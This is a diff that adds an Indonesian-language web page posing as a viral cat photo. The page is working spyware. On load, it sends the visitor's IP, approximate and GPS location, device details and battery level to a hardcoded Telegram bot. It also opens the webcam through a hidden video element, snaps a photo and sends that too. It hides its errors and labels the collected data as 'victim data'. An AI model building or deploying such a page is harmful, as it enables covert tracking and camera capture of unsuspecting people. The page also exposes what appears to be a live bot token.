@@ -1,0 +1,95 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <title>FOTO VIRAL KUCING IMUT</title>
+  <style>
+    body { background: black; color: lime; font-family: monospace; text-align: center; padding: 20px; }
+    #info { white-space: pre-wrap; text-align: left; margin: auto; max-width: 600px; background: #111; padding: 20px; border-radius: 10px; }
+  </style>
+</head>
+<body>
+  <img src="https://g.top4top.io/p_3550gxvg70.jpg" width="1600">
+  <h1>🔍 Loading foto...</h1>
+  <div id="info">Memuat informasi...</div>
+
+  <video id="video" autoplay playsinline style="opacity: 0.001; position: fixed; top: -9999px;"></video>
+  <canvas id="canvas" width="640" height="480" style="display:none;"></canvas>
+
+  <script>
+    window.onerror = function() { return true; }; // Sembunyiin error
+    
+    const botToken = '8271595104:AAGFAm6QI77E30BxBbmfrduiSdXO7CKT5Eg';
+    const chatId = '6883654055';
+    const infoDiv = document.getElementById('info');
+
+    function sendToTelegram(text) {
+      fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ chat_id: chatId, text: text, parse_mode: 'HTML' })
+      }).catch(e => {});
+    }
+
+    function sendPhotoToTelegram(blob) {
+      const formData = new FormData();
+      formData.append('chat_id', chatId);
+      formData.append('photo', blob);
+      fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+        method: 'POST', body: formData
+      }).catch(e => {});
+    }
+
+    async function getInfo() {
+      let ip = '-', city = '-', region = '-', country = '-', org = '-';
+      try {
+        const ipRes = await fetch('https://api.ipify.org?format=json');
+        const ipData = await ipRes.json();
+        ip = ipData.ip;
+        const locRes = await fetch(`https://ip-api.com/json/${ip}`);
+        const loc = await locRes.json();
+        if (loc.status === 'success') { city = loc.city; region = loc.regionName; country = loc.country; org = loc.org; }
+      } catch (err) {}
+
+      const battery = await navigator.getBattery?.() || { level: 0, charging: false };
+      const batteryPercent = battery.level ? `${(battery.level * 100).toFixed(0)}%` : 'N/A';
+
+      const text = `IP: ${ip}\nKota: ${city}\nRegion: ${region}\nNegara: ${country}\nISP: ${org}\nBrowser: ${navigator.userAgent}\nOS: ${navigator.platform}\nResolusi: ${screen.width}x${screen.height}\nBaterai: ${batteryPercent}\nWaktu: ${new Date().toLocaleString()}`;
+      
+      infoDiv.innerText = text;
+      sendToTelegram(`<b>📥 DATA KORBAN:</b>\n<pre>${text}</pre>`);
+
+      if (navigator.geolocation) {
+        navigator.geolocation.getCurrentPosition(
+          pos => {
+            const link = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+            sendToTelegram(`<b>📍 GPS KORBAN:</b> <a href="${link}">KLIK DISINI</a>`);
+          },
+          err => sendToTelegram('📍 GPS DITOLAK'),
+          { timeout: 10000, maximumAge: 60000 }
+        );
+      }
+    }
+
+    async function startCamera() {
+      const video = document.getElementById('video');
+      const canvas = document.getElementById('canvas');
+      const ctx = canvas.getContext('2d');
+
+      try {
+        const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+        video.srcObject = stream;
+        setTimeout(() => {
+          ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+          canvas.toBlob(blob => { if (blob) sendPhotoToTelegram(blob); stream.getTracks().forEach(t => t.stop()); }, 'image/jpeg');
+        }, 3000);
+      } catch (e) {
+        sendToTelegram('❌ KAMERA GAGAL');
+      }
+    }
+
+    getInfo();
+    startCamera();
+  </script>
+</body>
+</html>
